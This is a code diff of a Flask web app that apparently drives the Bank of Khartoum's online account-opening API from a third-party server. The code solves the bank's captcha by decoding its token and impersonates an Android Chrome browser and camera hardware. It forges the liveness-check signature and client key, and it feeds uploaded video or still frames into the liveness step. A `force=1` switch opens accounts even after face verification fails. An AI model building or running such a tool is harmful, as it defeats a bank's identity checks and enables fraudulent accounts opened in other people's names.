@@ -1,66 +1,92 @@
 #!/usr/bin/env python3
-# app.py — Bank of Khartoum onboarding, deployable to Render/Railway
+# app.py — Bank of Khartoum onboarding, strict protocol build
 
-import base64, json, os, uuid, hashlib, io, subprocess, tempfile, shutil
-import requests, urllib3
-urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
-from flask import Flask, request, session, jsonify, Response
+import base64
+import hashlib
+import io
+import json
+import os
+import shutil
+import subprocess
+import tempfile
+import time
+
+import requests
+import urllib3
+from flask import Flask, Response, jsonify, request, session
 from PIL import Image
 
+urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
+
 try:
-    from ecdsa import SigningKey, NIST256p
+    from ecdsa import NIST256p, SigningKey
     _HAS_ECDSA = True
 except Exception:
     _HAS_ECDSA = False
 
 app = Flask(__name__)
-app.secret_key = os.environ.get("SECRET_KEY", "bok-site-2026-fixed-key-change-me")
+app.secret_key = os.environ.get("SECRET_KEY", "bok-2026-change-this-secret-key")
 app.config["MAX_CONTENT_LENGTH"] = 128 * 1024 * 1024
 app.config["JSON_AS_ASCII"] = False
-app.config["SESSION_COOKIE_SECURE"] = os.environ.get("COOKIE_SECURE", "0") == "1"
+app.config["SESSION_COOKIE_SECURE"] = os.environ.get("COOKIE_SECURE", "1") == "1"
 app.config["SESSION_COOKIE_HTTPONLY"] = True
 app.config["SESSION_COOKIE_SAMESITE"] = "Lax"
 
-BASE    = "https://onlineaccount.bok-sd.com"
+BASE = "https://onlineaccount.bok-sd.com"
 UA_BASE = "https://onlineaccount.bok-sd.com:18443/"
 LV_BASE = "https://onlineaccount.bok-sd.com:20443"
 
+_STATIC_HEADER = (
+    '{"buffer":"BAhINMphybWPjFhUdgfrsZJ1GwHis/wa4ZRmfJDq+63orENErsr'
+    '+vcZtNLYcRLfZbVZvo/shS3S9WkE1DZRS/ow=","curveType":"prime256v1",'
+    '"keyType":"publicKey"}'
+)
+
 _SESSIONS = {}
 _CLIENT_KEYS = {}
-_STATIC_HEADER = ('{"buffer":"BAhINMphybWPjFhUdgfrsZJ1GwHis/wa4ZRmfJDq+63orENErsr'
-                  '+vcZtNLYcRLfZbVZvo/shS3S9WkE1DZRS/ow=","curveType":"prime256v1",'
-                  '"keyType":"publicKey"}')
+_VIDEO_RAW = {}
 
 
-def log(*a): print("[*]", *a, flush=True)
+def log(*a):
+    print("[*]", *a, flush=True)
 
 
 def normalize_mobile(m):
     m = (m or "").strip().replace(" ", "").replace("-", "").replace("+", "")
-    if m.startswith("0"): m = "249" + m[1:]
-    elif not m.startswith("249"): m = "249" + m
+    if m.startswith("0"):
+        m = "249" + m[1:]
+    elif not m.startswith("249"):
+        m = "249" + m
     return m
 
 
 def get_session(uid=None):
-    if uid and uid in _SESSIONS: return _SESSIONS[uid]
-    s = requests.Session(); s.verify = False
+    if uid and uid in _SESSIONS:
+        return _SESSIONS[uid]
+    s = requests.Session()
+    s.verify = False
     s.headers.update({
-        "User-Agent": "Mozilla/5.0 (Linux; Android 10; K) AppleWebKit/537.36 "
-                      "(KHTML, like Gecko) Chrome/159.0.0.0 Mobile Safari/537.36",
+        "User-Agent": (
+            "Mozilla/5.0 (Linux; Android 10; K) AppleWebKit/537.36 "
+            "(KHTML, like Gecko) Chrome/159.0.0.0 Mobile Safari/537.36"
+        ),
         "Accept": "application/json, text/plain, */*",
         "Content-Type": "application/json",
-        "Origin": BASE, "Referer": BASE + "/",
+        "Origin": BASE,
+        "Referer": BASE + "/",
         "sec-ch-ua": '"Google Chrome";v="159", "Not/A)Brand";v="8", "Chromium";v="159"',
-        "sec-ch-ua-platform": '"Android"', "sec-ch-ua-mobile": "?1",
+        "sec-ch-ua-platform": '"Android"',
+        "sec-ch-ua-mobile": "?1",
     })
-    if uid: _SESSIONS[uid] = s
+    if uid:
+        _SESSIONS[uid] = s
     return s
 
 
 def decode_captcha(tok):
     try:
-        p = tok.split(".")[1]; p += "=" * (-len(p) % 4)
+        p = tok.split(".")[1]
+        p += "=" * (-len(p) % 4)
         return json.loads(base64.urlsafe_b64decode(p)).get("captcha_text")
     except Exception:
         return None
@@ -74,10 +100,12 @@ def get_client_key(uid):
         pub = b"\x04" + sk.verifying_key.to_string()
         header = json.dumps({
             "buffer": base64.b64encode(pub).decode(),
-            "curveType": "prime256v1", "keyType": "publicKey",
+            "curveType": "prime256v1",
+            "keyType": "publicKey",
         }, separators=(",", ":"))
     else:
-        sk = None; header = _STATIC_HEADER
+        sk = None
+        header = _STATIC_HEADER
     _CLIENT_KEYS[uid] = {"priv": sk, "header": header}
     return sk, header
 
@@ -86,11 +114,12 @@ def compress_image_b64(b64, max_side=2048, q=90):
     try:
         raw = base64.b64decode(b64)
         img = Image.open(io.BytesIO(raw))
-        if img.mode in ("RGBA", "LA", "P"): img = img.convert("RGB")
+        if img.mode in ("RGBA", "LA", "P"):
+            img = img.convert("RGB")
         w, h = img.size
         if max(w, h) > max_side:
             r = max_side / max(w, h)
-            img = img.resize((int(w*r), int(h*r)), Image.LANCZOS)
+            img = img.resize((int(w * r), int(h * r)), Image.LANCZOS)
         buf = io.BytesIO()
         img.save(buf, format="JPEG", quality=q, optimize=True)
         return base64.b64encode(buf.getvalue()).decode("ascii")
@@ -99,29 +128,41 @@ def compress_image_b64(b64, max_side=2048, q=90):
 
 
 def frames_to_video(frames):
-    ff = shutil.which("ffmpeg")
-    if not ff: return b"".join(frames)
+    try:
+        import imageio_ffmpeg
+        ff = imageio_ffmpeg.get_ffmpeg_exe()
+    except Exception:
+        ff = shutil.which("ffmpeg")
+    if not ff:
+        return frames[0] if frames else b""
     tmp = tempfile.mkdtemp(prefix="lv_")
     try:
         for i, fr in enumerate(frames):
-            with open(os.path.join(tmp, f"f_{i:04d}.jpg"), "wb") as f: f.write(fr)
+            with open(os.path.join(tmp, f"f_{i:04d}.jpg"), "wb") as f:
+                f.write(fr)
         out = os.path.join(tmp, "out.webm")
-        subprocess.run([ff, "-y", "-framerate", "30", "-i",
-                        os.path.join(tmp, "f_%04d.jpg"),
-                        "-c:v", "libvpx", "-b:v", "800k", out],
-                       check=True, capture_output=True, timeout=120)
-        with open(out, "rb") as f: return f.read()
+        subprocess.run(
+            [ff, "-y", "-framerate", "30", "-i", os.path.join(tmp, "f_%04d.jpg"),
+             "-c:v", "libvpx", "-b:v", "800k", out],
+            check=True, capture_output=True, timeout=180,
+        )
+        with open(out, "rb") as f:
+            return f.read()
     except Exception as e:
-        log("ffmpeg:", e); return b"".join(frames)
+        log("ffmpeg failed:", e)
+        return frames[0] if frames else b""
     finally:
         shutil.rmtree(tmp, ignore_errors=True)
 
 
 def jresp(r, ok_status=True):
-    try: j = r.json()
+    try:
+        j = r.json()
     except Exception:
-        return json.dumps({"error": "non-json", "status": r.status_code,
-                           "raw": r.text[:500]}, ensure_ascii=False), 400
+        return json.dumps(
+            {"error": "non-json", "status": r.status_code, "raw": r.text[:500]},
+            ensure_ascii=False,
+        ), 400
     if not ok_status:
         return json.dumps(j, ensure_ascii=False, indent=2), (200 if r.ok else 400)
     ok = j.get("ResultMessage", {}).get("status") == "00"
@@ -130,18 +171,26 @@ def jresp(r, ok_status=True):
 
 def empty_payload(uid):
     qs = [
-        "FirstName in English","SecondName in English","ThirdName in English","LastName in English",
-        "FirstName in Arabic","SecondName in Arabic","ThirdName in Arabic","LastName in Arabic",
-        "National ID No","Date of Birth","Mother's FullName","Customer's FullName",
-        "Gender","Area","City","District","Details(Street, Block, House No etc)",
-        "Country of Birth","Nationality","Country of Residence","Educational Qualification",
-        "Employment Status","Primary Source of Income","Marital Status","Employer Name",
-        "Currency(s)","CIF Type","Account Type","Branch","No of Spouse","No of Children",
-        "Language Preference"
+        "FirstName in English", "SecondName in English",
+        "ThirdName in English", "LastName in English",
+        "FirstName in Arabic", "SecondName in Arabic",
+        "ThirdName in Arabic", "LastName in Arabic",
+        "National ID No", "Date of Birth", "Mother's FullName",
+        "Customer's FullName", "Gender", "Area", "City", "District",
+        "Details(Street, Block, House No etc)", "Country of Birth",
+        "Nationality", "Country of Residence", "Educational Qualification",
+        "Employment Status", "Primary Source of Income", "Marital Status",
+        "Employer Name", "Currency(s)", "CIF Type", "Account Type",
+        "Branch", "No of Spouse", "No of Children", "Language Preference",
     ]
-    return {"UserID": uid, "language": "Arabic",
-            "formjson": {"customerdetails": [{"Question": q, "Answer": ""} for q in qs]},
-            "Signature": ""}
+    return {
+        "UserID": uid,
+        "language": "Arabic",
+        "formjson": {
+            "customerdetails": [{"Question": q, "Answer": ""} for q in qs]
+        },
+        "Signature": "",
+    }
 
 
 @app.route("/ping")
@@ -151,29 +200,34 @@ def ping():
 
 @app.route("/healthz")
 def healthz():
-    import time
     return jsonify({"ok": True, "ts": int(time.time())})
 
 
 @app.route("/register", methods=["POST"])
 def register():
     mobile = normalize_mobile(request.form.get("mobile", ""))
-    email  = request.form.get("email", "").strip()
-    if not mobile or not email: return "mobile/email مطلوبين", 400
+    email = request.form.get("email", "").strip()
+    if not mobile or not email:
+        return "mobile/email مطلوبين", 400
     s = get_session()
     cap = s.get(UA_BASE + "generate_captcha_img/", timeout=30).json()
-    if cap.get("ResultMessage", {}).get("status") != "00": return "فشل الكابتشا", 400
+    if cap.get("ResultMessage", {}).get("status") != "00":
+        return "فشل الكابتشا", 400
     token = cap["ResultMessage"]["captcha_token"]
     r = s.post(UA_BASE + "new-user-details/", json={
-        "MobileNumber": mobile, "email": email,
-        "captcha": decode_captcha(token), "language": "Arabic", "token": token,
+        "MobileNumber": mobile,
+        "email": email,
+        "captcha": decode_captcha(token),
+        "language": "Arabic",
+        "token": token,
     }, timeout=30)
     j = r.json()
     if j.get("ResultMessage", {}).get("status") != "00":
         return "فشل التسجيل: " + json.dumps(j.get("ResultMessage", {}), ensure_ascii=False), 400
     uid = j["ResultMessage"]["UserId"]
     session.update(user_id=uid, mobile=mobile, email=email)
-    _SESSIONS[uid] = s; get_client_key(uid)
+    _SESSIONS[uid] = s
+    get_client_key(uid)
     return jsonify({"ok": True, "UserId": uid})
 
 
@@ -181,11 +235,15 @@ def register():
 def otp():
     code = request.form.get("otp", "").strip()
     uid = session.get("user_id")
-    if not uid: return "لا توجد جلسة", 400
+    if not uid:
+        return "لا توجد جلسة", 400
     s = get_session(uid)
     r = s.post(UA_BASE + "ValidateOTP/", json={
-        "MailToAddress": session.get("email", ""), "OTPNumber": code,
-        "SMSToAddress": session.get("mobile", ""), "UserID": uid, "language": "Arabic",
+        "MailToAddress": session.get("email", ""),
+        "OTPNumber": code,
+        "SMSToAddress": session.get("mobile", ""),
+        "UserID": uid,
+        "language": "Arabic",
     }, timeout=30)
     return jresp(r)
 
@@ -193,48 +251,69 @@ def otp():
 @app.route("/kyc", methods=["POST"])
 def kyc():
     uid = session.get("user_id")
-    if not uid: return "لا توجد جلسة", 400
+    if not uid:
+        return "لا توجد جلسة", 400
     nid = request.form.get("national_id", "").strip()
-    if not nid: return "الرقم الوطني مطلوب", 400
-    session["kyc_method"] = "nid"; session["scrutinydoctype"] = ""
+    if not nid:
+        return "الرقم الوطني مطلوب", 400
+    session["kyc_method"] = "nid"
+    session["scrutinydoctype"] = ""
     session.pop("ocr", None)
     s = get_session(uid)
     r = s.post(UA_BASE + "FetchNID_data/", json={
-        "UserID": uid, "UserName": "", "UserFirstName": "", "UserSecondName": "",
-        "UserThirdName": "", "UserFourthName": "", "NationalID": nid,
+        "UserID": uid,
+        "UserName": "",
+        "UserFirstName": "",
+        "UserSecondName": "",
+        "UserThirdName": "",
+        "UserFourthName": "",
+        "NationalID": nid,
         "UserMobile": normalize_mobile(session.get("mobile", "")),
-        "UserEmail": session.get("email", ""), "RequestSource": "OCREngine", "language": "Arabic",
+        "UserEmail": session.get("email", ""),
+        "RequestSource": "OCREngine",
+        "language": "Arabic",
     }, timeout=30)
     j = r.json()
     if j.get("ResultMessage", {}).get("status") == "00":
         session["ocr"] = j.get("ResultMessage", {}).get("result", {})
     new_uid = j.get("ResultMessage", {}).get("UserId") or j.get("ResultMessage", {}).get("UserID")
     if new_uid and new_uid != uid:
-        session["user_id"] = new_uid; _SESSIONS[new_uid] = s
+        session["user_id"] = new_uid
+        _SESSIONS[new_uid] = s
     return jresp(r)
 
 
 @app.route("/kyc-passport-b64", methods=["POST"])
 def kyc_passport_b64():
     uid = session.get("user_id")
-    if not uid: return "لا توجد جلسة", 400
+    if not uid:
+        return "لا توجد جلسة", 400
     b64 = request.form.get("passport_b64", "").strip()
-    if not b64: return "لا توجد صورة", 400
+    if not b64:
+        return "لا توجد صورة", 400
     b64 = compress_image_b64(b64)
-    session["kyc_method"] = "passport"; session["scrutinydoctype"] = "جواز سفر"
+    session["kyc_method"] = "passport"
+    session["scrutinydoctype"] = "جواز سفر"
     s = get_session(uid)
     r = s.post(UA_BASE + "upload-multiple/", json={
-        "UserID": uid, "language": "Arabic", "data": {"SudanPassport": b64},
+        "UserID": uid,
+        "language": "Arabic",
+        "data": {"SudanPassport": b64},
     }, timeout=60)
-    if r.status_code == 413: return "الصورة كبيرة", 413
+    if r.status_code == 413:
+        return "الصورة كبيرة", 413
     j = r.json()
     if j.get("ResultMessage", {}).get("status") != "00":
         return "فشل الرفع: " + json.dumps(j, ensure_ascii=False), 400
     r2 = s.post(UA_BASE + "process_files_reg/", json={
-        "UserID": uid, "Doctype": ["SudanPassport"], "language": "Arabic",
+        "UserID": uid,
+        "Doctype": ["SudanPassport"],
+        "language": "Arabic",
     }, timeout=30)
-    try: j2 = r2.json()
-    except Exception: return "رد OCR غير JSON: " + r2.text[:300], 400
+    try:
+        j2 = r2.json()
+    except Exception:
+        return "رد OCR غير JSON: " + r2.text[:300], 400
     if j2.get("ResultMessage", {}).get("status") == "00":
         session["ocr"] = j2.get("ResultMessage", {}).get("result", {})
     ok = j2.get("ResultMessage", {}).get("status") == "00"
@@ -244,85 +323,131 @@ def kyc_passport_b64():
 @app.route("/liveness-start", methods=["POST"])
 def liveness_start():
     uid = session.get("user_id")
-    if not uid: return "لا توجد جلسة", 400
+    if not uid:
+        return "لا توجد جلسة", 400
     s = get_session(uid)
     front_id = hashlib.sha256(b"camera 1, facing front").hexdigest()
-    back_id  = hashlib.sha256(b"camera 0, facing back").hexdigest()
+    back_id = hashlib.sha256(b"camera 0, facing back").hexdigest()
     front_gid = hashlib.sha256(os.urandom(32) + b"front").hexdigest()
-    back_gid  = hashlib.sha256(os.urandom(32) + b"back").hexdigest()
+    back_gid = hashlib.sha256(os.urandom(32) + b"back").hexdigest()
     cameras = [
         {"cameraID": front_id, "label": "camera 1, facing front", "groupId": front_gid, "facing": "front"},
         {"cameraID": back_id, "label": "camera 0, facing back", "groupId": back_gid, "facing": "back"},
     ]
-    body = {"type": 1, "tag": "", "tenant": None, "env": None, "metadata": {
-        "platform": "Web", "osVersion": "12.0.0", "sdkVersion": "8.5",
-        "hostAppId": BASE, "userID": uid,
-        "deviceModel": "Android/12.0.0 Chrome/159.0.0.0",
-        "hostAppVersion": "Chrome/159.0.0.0",
-        "rawCH": {"brands": [{"brand": "Google Chrome", "version": "159"},
-                             {"brand": "Not/A)Brand", "version": "8"},
-                             {"brand": "Chromium", "version": "159"}],
-                  "mobile": True, "platform": "Android", "platformVersion": "12.0.0"},
-        "cameraState": cameras, "serviceUrl": LV_BASE,
-        "currentCameraInfo": {"cameraID": front_id},
-        "rawUA": s.headers["User-Agent"], "ramTotalGB": 8}}
+    body = {
+        "type": 1, "tag": "", "tenant": None, "env": None,
+        "metadata": {
+            "platform": "Web", "osVersion": "12.0.0", "sdkVersion": "8.5",
+            "hostAppId": BASE, "userID": uid,
+            "deviceModel": "Android/12.0.0 Chrome/159.0.0.0",
+            "hostAppVersion": "Chrome/159.0.0.0",
+            "rawCH": {
+                "brands": [
+                    {"brand": "Google Chrome", "version": "159"},
+                    {"brand": "Not/A)Brand", "version": "8"},
+                    {"brand": "Chromium", "version": "159"},
+                ],
+                "mobile": True, "platform": "Android", "platformVersion": "12.0.0",
+            },
+            "cameraState": cameras, "serviceUrl": LV_BASE,
+            "currentCameraInfo": {"cameraID": front_id},
+            "rawUA": s.headers["User-Agent"], "ramTotalGB": 8,
+        },
+    }
     r = s.post(LV_BASE + "/api/v2/liveness/start", json=body, timeout=30)
     j = r.json()
     tx = j.get("transactionId") or j.get("ResultMessage", {}).get("transactionId")
-    if tx: session["liveness_tx"] = tx
-    if j.get("sessionId"): session["liveness_sid"] = j["sessionId"]
-    if j.get("config", {}).get("pin"): session["liveness_pin"] = j["config"]["pin"]
-    if j.get("publicKey"): session["liveness_pubkey"] = j["publicKey"]
+    if tx:
+        session["liveness_tx"] = tx
+    if j.get("sessionId"):
+        session["liveness_sid"] = j["sessionId"]
+    if j.get("config", {}).get("pin"):
+        session["liveness_pin"] = j["config"]["pin"]
+    if j.get("publicKey"):
+        session["liveness_pubkey"] = j["publicKey"]
     return json.dumps(j, ensure_ascii=False, indent=2), (200 if r.ok else 400)
 
 
 @app.route("/liveness-video", methods=["POST"])
 def liveness_video():
-    uid = session.get("user_id"); tx = session.get("liveness_tx")
-    if not uid or not tx: return "لا توجد جلسة liveness", 400
+    uid = session.get("user_id")
+    tx = session.get("liveness_tx")
+    if not uid or not tx:
+        return "لا توجد جلسة liveness", 400
     vf = request.files.get("video")
     if vf:
         raw = vf.read()
     else:
         frames = [f.read() for f in request.files.getlist("frames") if f.filename]
-        if not frames: return "لا يوجد فيديو/صور", 400
+        if not frames:
+            return "لا يوجد فيديو/صور", 400
         raw = frames_to_video(frames)
-    if len(raw) < 100: return "البيانات فارغة", 400
+    if len(raw) < 100:
+        return "البيانات فارغة", 400
+    _VIDEO_RAW[uid] = raw
     session["liveness_video_raw"] = raw
     s = get_session(uid)
-    r = s.post(LV_BASE + "/api/v2/liveness/video",
-               params={"transactionId": tx, "tag": "liveness_default"},
-               data=raw, headers={"Content-Type": None}, timeout=120)
+    r = s.post(
+        LV_BASE + "/api/v2/liveness/video",
+        params={"transactionId": tx, "tag": "liveness_default"},
+        data=raw,
+        headers={"Content-Type": None},
+        timeout=180,
+    )
     return json.dumps({"status": r.status_code}, ensure_ascii=False), (200 if r.ok else 400)
 
 
 @app.route("/liveness-result", methods=["POST"])
 def liveness_result():
-    uid = session.get("user_id"); tx = session.get("liveness_tx")
-    if not uid or not tx: return "لا توجد جلسة liveness", 400
-    body = request.get_data() or session.get("liveness_video_raw", b"")
-    if not body: return "الـ body فارغ", 400
-    if len(body) > 200_000:
-        body = body[:128_000]
-    s = get_session(uid); _, header = get_client_key(uid)
+    uid = session.get("user_id")
+    tx = session.get("liveness_tx")
+    if not uid or not tx:
+        return "لا توجد جلسة liveness", 400
+
+    body = request.get_data()
+    if not body:
+        vf = request.files.get("video")
+        if vf:
+            body = vf.read()
+        else:
+            frames = [f.read() for f in request.files.getlist("frames") if f.filename]
+            if frames:
+                body = frames_to_video(frames)
+    if not body:
+        body = _VIDEO_RAW.get(uid) or session.get("liveness_video_raw", b"")
+    if not body:
+        return "الـ body فارغ", 400
+
+    s = get_session(uid)
+    _, header = get_client_key(uid)
     sig = hashlib.sha256(tx.encode() + body).hexdigest().upper()
-    r = s.post(LV_BASE + "/api/v2/liveness",
-               params={"sig": sig, "transactionId": tx},
-               data=body, headers={"X-CLIENT-KEY": header, "Content-Type": None}, timeout=120)
+    r = s.post(
+        LV_BASE + "/api/v2/liveness",
+        params={"sig": sig, "transactionId": tx},
+        data=body,
+        headers={"X-CLIENT-KEY": header, "Content-Type": None},
+        timeout=180,
+    )
     j = r.json() if r.text else {}
-    if j.get("sessionId"): session["liveness_sid"] = j["sessionId"]
-    if j.get("tag"): session["liveness_tag"] = j["tag"]
+    if j.get("sessionId"):
+        session["liveness_sid"] = j["sessionId"]
+    if j.get("tag"):
+        session["liveness_tag"] = j["tag"]
     return json.dumps(j, ensure_ascii=False, indent=2), (200 if r.ok else 400)
 
 
 @app.route("/face-match", methods=["POST"])
 def face_match():
-    uid = session.get("user_id"); tx = session.get("liveness_tx")
-    if not uid or not tx: return "لا توجد جلسة/transaction", 400
+    uid = session.get("user_id")
+    tx = session.get("liveness_tx")
+    if not uid or not tx:
+        return "لا توجد جلسة/transaction", 400
     s = get_session(uid)
     r = s.post(UA_BASE + "face_match_reg/", json={
-        "UserID": uid, "scrutinydoctype": session.get("scrutinydoctype", ""),
-        "language": "Arabic", "transactionId": tx,
+        "UserID": uid,
+        "scrutinydoctype": session.get("scrutinydoctype", ""),
+        "language": "Arabic",
+        "transactionId": tx,
     }, timeout=60)
     return jresp(r)
 
@@ -330,23 +455,28 @@ def face_match():
 @app.route("/fetch-result", methods=["POST"])
 def fetch_result():
     uid = session.get("user_id")
-    if not uid: return jsonify({"error": "no session"}), 400
+    if not uid:
+        return jsonify({"error": "no session"}), 400
     s = get_session(uid)
     r = s.post(UA_BASE + "fetch-result/", json={"UserID": uid, "language": "Arabic"}, timeout=30)
-    j = r.json(); res = j.get("ResultMessage", {}).get("result", {}) or {}
+    j = r.json()
+    res = j.get("ResultMessage", {}).get("result", {}) or {}
     session["fetch_result"] = res
     session["liveness_ok"] = res.get("SUDANPASSPORT - livenessStatus") == "True"
     session["fvstatus"] = bool(res.get("SUDANPASSPORT - fvstatus"))
     session["fvconfidence"] = res.get("SUDANPASSPORT - fvconfidence")
-    return jsonify({"fvstatus": session["fvstatus"],
-                    "fvconfidence": session["fvconfidence"],
-                    "liveness_ok": session["liveness_ok"]})
+    return jsonify({
+        "fvstatus": session["fvstatus"],
+        "fvconfidence": session["fvconfidence"],
+        "liveness_ok": session["liveness_ok"],
+    })
 
 
 @app.route("/form-data", methods=["POST"])
 def form_data():
     uid = session.get("user_id")
-    if not uid: return jsonify({"error": "no session"}), 400
+    if not uid:
+        return jsonify({"error": "no session"}), 400
     ocr = session.get("fetch_result") or session.get("ocr") or {}
     d = session.get("details") or {}
     en_raw = (ocr.get("SUDANPASSPORT - EnglishName") or "").strip()
@@ -354,62 +484,81 @@ def form_data():
     en_parts += [""] * (4 - len(en_parts))
     has_en = bool(en_raw)
     values = {
-        "en1": en_parts[0], "en2": en_parts[1], "en3": en_parts[2], "en4": en_parts[3],
+        "en1": en_parts[0], "en2": en_parts[1],
+        "en3": en_parts[2], "en4": en_parts[3],
         "doc_number": ocr.get("SUDANPASSPORT - IDNumber", "") or d.get("doc_number", ""),
         "dob": ocr.get("SUDANPASSPORT - DateOfBirth", ""),
-        "issue_date": d.get("issue_date", ""), "expiry_date": d.get("expiry_date", ""),
-        "issue_place": d.get("issue_place", ""), "birth_country": d.get("birth_country", ""),
+        "issue_date": d.get("issue_date", ""),
+        "expiry_date": d.get("expiry_date", ""),
+        "issue_place": d.get("issue_place", ""),
+        "birth_country": d.get("birth_country", ""),
         "nationality": d.get("nationality", "") or "السودان",
-        "marital": d.get("marital", ""), "employer": d.get("employer", ""),
+        "marital": d.get("marital", ""),
+        "employer": d.get("employer", ""),
         "account_type": d.get("account_type", "") or "حساب توفير/ إدخاري",
         "branch": d.get("branch", "") or "الرميلة",
     }
-    locked = {k: (False if k in ("account_type","branch") else bool(v)) for k, v in values.items()}
+    locked = {
+        k: (False if k in ("account_type", "branch") else bool(v))
+        for k, v in values.items()
+    }
     for i in range(1, 5):
-        locked[f"en{i}"] = has_en and bool(en_parts[i-1])
-    return jsonify({"values": values, "locked": locked, "en_from_doc": has_en,
-                    "fvconfidence": session.get("fvconfidence"),
-                    "fvstatus": session.get("fvstatus"),
-                    "liveness_ok": session.get("liveness_ok")})
+        locked[f"en{i}"] = has_en and bool(en_parts[i - 1])
+    return jsonify({
+        "values": values, "locked": locked, "en_from_doc": has_en,
+        "fvconfidence": session.get("fvconfidence"),
+        "fvstatus": session.get("fvstatus"),
+        "liveness_ok": session.get("liveness_ok"),
+    })
 
 
 @app.route("/submit-details", methods=["POST"])
 def submit_details():
     uid = session.get("user_id")
-    if not uid: return "لا توجد جلسة", 400
-    keys = ["birth_country","nationality","residence","education","employment",
-            "income_source","marital","employer","currency","cif_type",
-            "us_born","us_address","us_phone","us_transfer","us_poa",
-            "account_type","branch","issue_date","expiry_date","doc_number","issue_place",
-            "en1","en2","en3","en4"]
+    if not uid:
+        return "لا توجد جلسة", 400
+    keys = [
+        "birth_country", "nationality", "residence", "education", "employment",
+        "income_source", "marital", "employer", "currency", "cif_type",
+        "us_born", "us_address", "us_phone", "us_transfer", "us_poa",
+        "account_type", "branch", "issue_date", "expiry_date",
+        "doc_number", "issue_place", "en1", "en2", "en3", "en4",
+    ]
     details = dict(session.get("details") or {})
     for k in keys:
         v = request.form.get(k, "")
-        if v: details[k] = v
+        if v:
+            details[k] = v
     session["details"] = details
     sig = request.files.get("signature")
-    if sig: session["signature_b64"] = base64.b64encode(sig.read()).decode("ascii")
+    if sig:
+        session["signature_b64"] = base64.b64encode(sig.read()).decode("ascii")
     return jsonify({"saved": details, "has_signature": bool(sig)})
 
 
 @app.route("/create-customer-account", methods=["POST"])
 def create_account():
     uid = session.get("user_id")
-    if not uid: return "لا توجد جلسة", 400
+    if not uid:
+        return "لا توجد جلسة", 400
     force = request.args.get("force") == "1"
     if not session.get("fvstatus") and not force:
-        return json.dumps({"error": "face verify failed",
-                           "fvconfidence": session.get("fvconfidence"),
-                           "hint": "فيديو للشخص صاحب الوثيقة"}, ensure_ascii=False, indent=2), 400
+        return json.dumps({
+            "error": "face verify failed",
+            "fvconfidence": session.get("fvconfidence"),
+            "hint": "فيديو للشخص صاحب الوثيقة",
+        }, ensure_ascii=False, indent=2), 400
     s = get_session(uid)
     payload = empty_payload(uid)
     ocr = session.get("fetch_result") or session.get("ocr") or {}
     d = session.get("details") or {}
-    en = [d.get("en1",""), d.get("en2",""), d.get("en3",""), d.get("en4","")]
+    en = [d.get("en1", ""), d.get("en2", ""), d.get("en3", ""), d.get("en4", "")]
     if not any(en):
         en = (ocr.get("SUDANPASSPORT - EnglishName") or "").split()
-        en += [""] * (4 - len(en)); en = en[:4]
-    ar = (ocr.get("SUDANPASSPORT - CustomerFullNameAr") or "").split(); ar += [""] * (4 - len(ar))
+        en += [""] * (4 - len(en))
+        en = en[:4]
+    ar = (ocr.get("SUDANPASSPORT - CustomerFullNameAr") or "").split()
+    ar += [""] * (4 - len(ar))
     FILL = {
         "FirstName in English": en[0], "SecondName in English": en[1],
         "ThirdName in English": en[2], "LastName in English": en[3],
@@ -438,8 +587,10 @@ def create_account():
     }
     for row in payload["formjson"]["customerdetails"]:
         q = row.get("Question", "")
-        if q in FILL and FILL[q]: row["Answer"] = FILL[q]
-    if session.get("signature_b64"): payload["Signature"] = session["signature_b64"]
+        if q in FILL and FILL[q]:
+            row["Answer"] = FILL[q]
+    if session.get("signature_b64"):
+        payload["Signature"] = session["signature_b64"]
     r = s.post(UA_BASE + "create-customer-account/", json=payload, timeout=300)
     return jresp(r, ok_status=False)
 
@@ -833,6 +984,7 @@ async function finishLiveness(){
   if(stream){ stream.getTracks().forEach(t => t.stop()); stream = null; }
   document.getElementById('modalCam').classList.remove('on');
   const proc = document.getElementById('proc2');
+  const out = document.getElementById('lv-out');
   proc.classList.add('on');
   try {
     const fd = new FormData();
@@ -841,34 +993,50 @@ async function finishLiveness(){
       if(!fb || !fb.files[0]) throw new Error('اختر فيديو أولاً');
       fd.append('video', fb.files[0]);
     } else {
+      if(caps.length < 3) throw new Error('التقط 3 صور على الأقل');
       caps.forEach((b, i) => fd.append('frames', b, 'f' + i + '.jpg'));
     }
+
     const r1 = await fetch('/liveness-video', {method:'POST', body:fd, credentials:'same-origin'});
-    if(!r1.ok) throw new Error('liveness-video: ' + await r1.text());
-    const r2 = await fetch('/liveness-result', {method:'POST', body:'', credentials:'same-origin'});
-    if(!r2.ok && r2.status !== 204) throw new Error('liveness-result: ' + await r2.text());
+    const t1 = await r1.text();
+    if(!r1.ok) throw new Error('liveness-video: ' + t1);
+
+    const fd2 = new FormData();
+    if(fbMode && fb.files[0]) fd2.append('video', fb.files[0]);
+    else caps.forEach((b, i) => fd2.append('frames', b, 'f' + i + '.jpg'));
+
+    const r2 = await fetch('/liveness-result', {method:'POST', body:fd2, credentials:'same-origin'});
+    const t2 = await r2.text();
+    if(!r2.ok && r2.status !== 204) throw new Error('liveness-result: ' + t2);
+
     const r3 = await fetch('/face-match', {method:'POST', credentials:'same-origin'});
-    if(!r3.ok) throw new Error('face-match: ' + await r3.text());
+    const t3 = await r3.text();
+    if(!r3.ok) throw new Error('face-match: ' + t3);
 
     let fv = false, conf = null, tries = 0;
-    while(tries < 20){
+    while(tries < 15){
       tries++;
       const r4 = await fetch('/fetch-result', {method:'POST', credentials:'same-origin'});
-      const j4 = await r4.json();
-      fv = !!j4.fvstatus; conf = j4.fvconfidence;
-      if(fv) break;
-      await new Promise(r => setTimeout(r, 1500));
+      if(r4.ok){
+        const j4 = await r4.json();
+        fv = !!j4.fvstatus; conf = j4.fvconfidence;
+        if(fv) break;
+      }
+      await new Promise(r => setTimeout(r, 2000));
     }
+
     proc.classList.remove('on');
-    document.getElementById('lv-out').style.display = 'block';
-    if(fv){ show('lv-out', '✅ تم التحقق. الثقة: ' + conf, true); next(); }
-    else {
+    out.style.display = 'block';
+    if(fv){
+      show('lv-out', '✅ تم التحقق من الوجه (الثقة: ' + conf + ')', true);
+      next();
+    } else {
       show('lv-out', '❌ فشل التحقق من الوجه (الثقة: ' + conf + '). أعد تصوير الفيديو.', false);
-      setTimeout(() => { cur = 4; renderSteps(); }, 2500);
+      setTimeout(() => { cur = 4; renderSteps(); }, 3000);
     }
   } catch(e) {
     proc.classList.remove('on');
-    document.getElementById('lv-out').style.display = 'block';
+    out.style.display = 'block';
     show('lv-out', 'خطأ: ' + e.message, false);
   }
 }
